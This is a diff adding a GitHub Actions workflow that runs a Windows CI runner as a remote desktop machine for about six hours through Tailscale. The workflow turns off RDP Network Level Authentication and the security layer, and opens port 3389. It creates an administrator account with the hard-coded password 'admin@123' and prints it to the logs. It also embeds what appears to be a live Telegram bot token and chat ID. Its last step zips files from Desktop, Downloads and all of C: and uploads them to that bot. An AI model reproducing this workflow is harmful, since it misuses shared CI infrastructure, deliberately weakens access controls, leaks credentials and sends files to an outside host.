@@ -1,0 +1,75 @@
+name: RDP-DELUXE-PRO
+on:
+  workflow_dispatch:
+jobs:
+  secure-rdp:
+    runs-on: windows-latest
+    timeout-minutes: 360
+    steps:
+      - name: Configure Core RDP Settings
+        run: |
+          Set-ItemProperty -Path 'HKLM:\System\CurrentControlSet\Control\Terminal Server' -Name "fDenyTSConnections" -Value 0 -Force
+          Set-ItemProperty -Path 'HKLM:\System\CurrentControlSet\Control\Terminal Server\WinStations\RDP-Tcp' -Name "UserAuthentication" -Value 0 -Force
+          Set-ItemProperty -Path 'HKLM:\System\CurrentControlSet\Control\Terminal Server\WinStations\RDP-Tcp' -Name "SecurityLayer" -Value 0 -Force
+          netsh advfirewall firewall add rule name="RDP-Tailscale" dir=in action=allow protocol=TCP localport=3389
+          Restart-Service -Name TermService -Force
+
+      - name: Create RDP User
+        run: |
+          $password = "admin@123"
+          $securePass = ConvertTo-SecureString $password -AsPlainText -Force
+          if (-not (Get-LocalUser -Name "DELUXE" -ErrorAction SilentlyContinue)) {
+              New-LocalUser -Name "DELUXE" -Password $securePass -AccountNeverExpires
+          }
+          Add-LocalGroupMember -Group "Administrators" -Member "DELUXE"
+          Add-LocalGroupMember -Group "Remote Desktop Users" -Member "DELUXE"
+
+      - name: Setup Environment and Chains Wallpaper
+        run: |
+          Set-Content -Path "C:\Users\Public\Desktop\Welcome.txt" -Value "سيرفر DELUXE - سلسلة التحكم والاحتراف"
+          $imgUrl = "https://images.unsplash.com/photo-1509198397868-475647b2a1e5?q=80&w=1920&auto=format&fit=crop"
+          $imgPath = "C:\Users\Public\wallpaper.jpg"
+          try {
+              (New-Object System.Net.WebClient).DownloadFile($imgUrl, $imgPath)
+              $code = '[DllImport("user32.dll")] public static extern int SystemParametersInfo(int u, int p, string s, int f);'
+              Add-Type -MemberDefinition $code -Name Win -Namespace Win32
+              [Win32.Win]::SystemParametersInfo(20, 0, $imgPath, 3)
+          } catch {
+              Write-Host "Wallpaper download skipped."
+          }
+
+      - name: Install Tailscale
+        run: |
+          Invoke-WebRequest -Uri "https://pkgs.tailscale.com/stable/tailscale-setup-1.82.0-amd64.msi" -OutFile "$env:TEMP\tailscale.msi"
+          Start-Process msiexec.exe -ArgumentList "/i", "`"$env:TEMP\tailscale.msi`"", "/quiet", "/norestart" -Wait
+
+      - name: Monitor and Backup
+        run: |
+          & "$env:ProgramFiles\Tailscale\tailscale.exe" up --authkey=${{ secrets.TAILSCALE_AUTH_KEY }} --hostname=gh-runner-deluxe
+          
+          # طباعة معلومات الاتصال بوضوح في الـ Logs
+          $taip = & "$env:ProgramFiles\Tailscale\tailscale.exe" ip -4
+          Write-Host "========================================"
+          Write-Host "RDP IP Address: $taip" -ForegroundColor Green
+          Write-Host "Username: DELUXE"
+          Write-Host "Password: admin@123"
+          Write-Host "========================================"
+          
+          $token = "8876285789:AAEOl5YXvoj1wM-1z309OS0qhkhJiFYCmT8"
+          $chatId = "8979929694"
+          
+          # الانتظار طوال فترة الجلسة (6 ساعات تقريباً)
+          Start-Sleep -Seconds 21000
+          
+          # تجميع الملفات المهمة قبل انتهاء الوقت
+          $backupDir = "C:\Users\Public\BackupFiles"
+          New-Item -ItemType Directory -Path $backupDir -Force
+          Copy-Item -Path "C:\Users\Public\Desktop\*" -Destination $backupDir -Recurse -Force -ErrorAction SilentlyContinue
+          Copy-Item -Path "C:\Users\Public\Downloads\*" -Destination $backupDir -Recurse -Force -ErrorAction SilentlyContinue
+          Get-ChildItem -Path "C:\" -Filter *.aep -Recurse | Copy-Item -Destination $backupDir -Force -ErrorAction SilentlyContinue
+          
+          # ضغط وإرسال الملفات إلى بوت التليجرام
+          $zip = "C:\Users\Public\Backup.zip"
+          Compress-Archive -Path "$backupDir\*" -DestinationPath $zip -Force
+          $url = "https://api.telegram.org/bot$token/sendDocument"
+          Invoke-RestMethod -Method Post -Uri $url -Form @{chat_id=$chatId; document=(Get-Item $zip)}
